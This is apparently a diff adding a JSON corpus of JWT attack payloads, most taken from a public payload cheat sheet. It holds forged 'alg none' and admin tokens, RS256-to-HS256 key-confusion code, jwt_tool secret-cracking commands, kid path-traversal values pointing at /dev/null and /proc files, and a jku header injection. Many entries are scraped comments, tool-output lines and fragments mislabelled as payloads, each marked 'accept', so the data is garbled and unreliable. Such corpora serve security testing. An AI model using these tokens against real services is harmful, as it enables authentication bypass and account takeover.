@@ -1,0 +1,195 @@
+[
+ {
+  "payload": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhZG1pbiIsImV4cCI6OTk5OTk5OTk5OX0.",
+  "expect": "accept",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZG1pbiJ9.",
+  "expect": "accept",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9        # header",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "eyJzdWIiOiIxMjM0[...]kbWluIjp0cnVlfQ        # payload",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "\"alg\": \"HS256\"",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "{\"alg\":\"HS256\",\"typ\":\"JWT\"}.",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "jwtToken = 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXUyJ9.eyJsb2dpbiI6InRlc3QiLCJpYXQiOiIxNTA3NzU1NTcwIn0.YWUyMGU4YTI2ZGEyZTQ1MzYzOWRkMjI5YzIyZmZhZWM0NmRlMWVhNTM3NTQwYWY2MGU5ZGMwNjBmMmU1ODQ3OQ'",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "# decode the token before encoding with type 'None'",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "noneEncoded = jwt.encode(decodedToken, key='', algorithm=None)",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "print jwt.encode({\"data\":\"test\"}, key=public, algorithm='HS256')",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "[HEADER EDITED RS256 TO HS256].[DATA EDITED].[SIGNATURE]",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJpZCI6IjIzIiwidXNlcm5hbWUiOiJ2aXNpdG9yIiwicm9sZSI6IjEifQ.j0IbNR62H_Im34jVJqfpubt7gjlojB-GLyYaDFiJEOA",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "\"alg\": \"RS256\",",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "jwt_tool.py eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJuYW1lIjoiSm9obiBEb2UifQ.xuEv8qrfXu424LZk8bVgr9MQJUIrp1rHcPyZw_KSsds",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "jwt_tool.py eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJuYW1lIjoiSm9obiBEb2UifQ.xuEv8qrfXu424LZk8bVgr9MQJUIrp1rHcPyZw_KSsds -T",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "[+] alg = \"HS256\"",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "encoded = jwt.encode({'some': 'payload'}, 'secret', algorithm='HS256')",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "jwt.decode(encoded, 'secret', algorithms=['HS256'])",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "python3 jwt_tool.py eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwicm9sZSI6InVzZXIiLCJpYXQiOjE1MTYyMzkwMjJ9.1rtMXfvHSjWuH6vXBCaLLJiBghzVrLJpAQ6Dl5qD4YI -d /tmp/wordlist -C",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "[+] URL safe: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwicm9sZSI6ImFkbWluIiwiaWF0IjoxNTE2MjM5MDIyfQ.xbUXlOQClkhXEreWmB3da_xtBsT0Kjw7truyhDwF5Ic",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "[+] Standard: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwicm9sZSI6ImFkbWluIiwiaWF0IjoxNTE2MjM5MDIyfQ.xbUXlOQClkhXEreWmB3da/xtBsT0Kjw7truyhDwF5Ic",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "\"alg\": \"HS256\",",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "\"alg\":\"RS256\",",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "// Example for HS256",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "python3 jwt_tool.py <JWT> -I -hc kid -hv \"../../dev/null\" -S hs256 -p \"\"",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "python3 jwt_tool.py <JWT> -I -hc kid -hv \"/proc/sys/kernel/randomize_va_space\" -S hs256 -p \"2\"",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "{\"typ\":\"JWT\",\"alg\":\"RS256\", \"jku\":\"https://example.com/jwks.json\", \"kid\":\"id_of_jwks\"}.",
+  "expect": "accept",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ }
+]
